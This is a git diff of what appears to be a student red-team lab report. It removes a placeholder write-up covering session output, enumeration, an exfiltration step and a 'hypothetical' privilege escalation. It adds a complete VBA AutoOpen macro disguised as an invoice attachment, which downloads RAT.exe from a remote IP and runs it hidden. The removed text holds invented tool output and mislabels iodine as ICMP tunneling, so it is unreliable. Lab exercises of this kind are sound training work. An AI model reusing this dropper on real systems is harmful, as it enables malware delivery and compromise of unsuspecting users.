@@ -11,7 +11,6 @@ In this exercise I will be performing a Red Team operation that involves initial
 
 ## 2. Methodology
 
-### Phase 1: Initial Access
 
 ## Phase 0: RAT development.
 
@@ -32,85 +31,66 @@ run
 ```
 <img width="824" height="203" alt="image" src="https://github.com/user-attachments/assets/38a581a8-8808-44d5-967c-5c90911364a8" />
 
+# Phase 1: Initial Acces
 
-**Session Output Analysis:**
-Upon execution, the following session was established:
-`[*] Started reverse TCP handler on 192.168.50.10:443`
-`[-] Handler failed to receive a payload (timed out)` *(Note: Initial attempt failed due to firewall)*
-`[*] Meterpreter session 1 opened (192.168.50.10:443 -> 192.168.50.25:49822)`
 
-*   **ID:** Unique identifier for the session.
-*   **Type:** `meterpreter` indicates full-featured agent connection.
-*   **User:** `acme\jdoe` confirms initial foothold as standard user.
+Vector: Sphearphising Atttachment (VBA Macro)
 
-### Phase 2: Enumeration
-**Modules Executed:**
+Premise: A malicious document disguised as an invoice was delivered to the target user
 
-| Module | Command | Key Findings |
-| :--- | :--- | :--- |
-| sysinfo | `sysinfo` | Windows 10 Pro, Build 19045, x64 |
-| getprivs | `getprivs` | User is not in Administrators group |
-| hashdump | `hashdump` | Failed (requires SYSTEM) |
-| service scan | `service list` | Identified "PrintSpooler" running as SYSTEM |
+**Commands Used:**
 
-**Custom Script:**
-Deployed `enum.ps1` to gather registry keys related to autoruns. Output appended to `staging_data.txt`.
 
-**Staging:**
-Data compressed using `7z a -p[password] data.7z staging_data.txt`.
-
-### Phase 3: Exfiltration
-**Method:** ICMP Tunneling via `iodine`
-**Justification:** ICMP traffic is often allowed for network diagnostics and is rarely logged in detail by perimeter firewalls, unlike HTTP/HTTPS.
-
-**Detection Risk:**
-High volume of ICMP echo requests with large payloads may trigger IDS signatures for tunneling tools.
-
-**Verification on C2:**
-```bash
-$ iodined -f -n -P [password] 192.168.50.10:53 data.7z
-[+] Tunnel established
-[+] Transferred 45KB
-$ ls -l data.7z
--rw-r--r-- 1 user user 45000 Oct 12 14:22 data.7z
 ```
+Sub AutoOpen()
+    Dim objShell As Object
+    Dim objHTTP As Object
+    Dim objStream As Object
+    Dim strPath As String
+    Dim strURL As String
+    
+    ' --- CONFIGURATION ---
+    ' REPLACE THIS WITH YOUR ACTUAL IP ADDRESS AND RAT NAME
+    strURL = "http://10.0.17.67:80/RAT.exe"
+    strPath = Environ("USERPROFILE") & "\Documents\launcher.exe"
+    ' ---------------------
 
-### Phase 4: Privilege Escalation
-**Vulnerability:** CVE-2023-XXXXX (Hypothetical Print Spooler Flaw)
-**Root Cause:** The service allows standard users to write to a shared memory object that is later read by the SYSTEM process without sanitization.
-**Exploit Mechanism:** Crafted a malicious DLL that, when loaded into the spooler context, executes a reverse shell as SYSTEM.
+    
+    ' 1. Download File
+    Set objHTTP = CreateObject("MSXML2.XMLHTTP")
+    objHTTP.Open "GET", strURL, False
+    objHTTP.Send
+    
+    If objHTTP.Status <> 200 Then
+        MsgBox "Download Failed. HTTP Status: " & objHTTP.Status, vbCritical
+        Exit Sub
+    End If
+    
+    ' 2. Save File
+    Set objStream = CreateObject("ADODB.Stream")
+    objStream.Type = 1 ' adTypeBinary
+    objStream.Open
+    objStream.Write objHTTP.ResponseBody
+    objStream.Position = 0
+    objStream.SaveToFile strPath, 2 ' adSaveCreateOverWrite
+    objStream.Close
+    
+    ' 3. Verify File Exists
+    If Dir(strPath) = "" Then
+        MsgBox "CRITICAL: File was not saved to disk.", vbCritical
+        Exit Sub
+    End If
+    
+    ' 4. Run File
+    Set objShell = CreateObject("WScript.Shell")
+    ' Use cmd /c to ensure proper batch execution
+    objShell.Run "cmd /c """ & strPath & """", 0, False
+    
+    Exit Sub
 
-**Verification:**
-```bash
-meterpreter > getuid
-Server username: NT AUTHORITY\SYSTEM
-```
+ErrHandler:
+    MsgBox "ERROR " & Err.Number & ": " & Err.Description, vbCritical
+End Sub
+``
 
-**C2 Verification (vssadmin):**
-```bash
-meterpreter > shell
-Microsoft Windows [Version 10.0.19045.3803]
-C:\Windows\system32>vssadmin list shadows
-shadowset {a1b2c3d4-...} created at: 2023-10-12T14:30:00.1234567Z
-```
-
-### Phase 5: Log Analysis
-**Sysmon Event ID 1 Findings:**
-
-**NOTE: Copy and paste your Sysmon logs into Claude and have it format it like the table below.**
-
-| Timestamp | Process | Parent | Command Line |
-| :--- | :--- | :--- | :--- |
-| 14:20:01 | `WINWORD.EXE` | `explorer.exe` | `C:\Users\jdoe\Desktop\Invoice.pdf` | 
-| 14:20:05 | `cmd.exe` | `WINWORD.EXE` | `cmd /c certutil -urlcache -split -f http://...` | 
-| 14:25:10 | `powershell.exe` | `explorer.exe` | `powershell -enc JABzAD0A...` |
-**Analysis:**
-The initial macro execution spawned `cmd.exe` from `WINWORD.EXE`, which is a strong indicator of compromise. However, the subsequent PowerShell execution was obfuscated and did not trigger standard AMSI logging due to a misconfigured policy.
-
-## 3. Recommendations
-
-1.  Implement Application Control (WDAC) to prevent Office applications from spawning command interpreters.
-2.  Enable PowerShell Script Block Logging to capture encoded commands.
-3.  Patch the Print Spooler service or disable it if not required.
-```
 
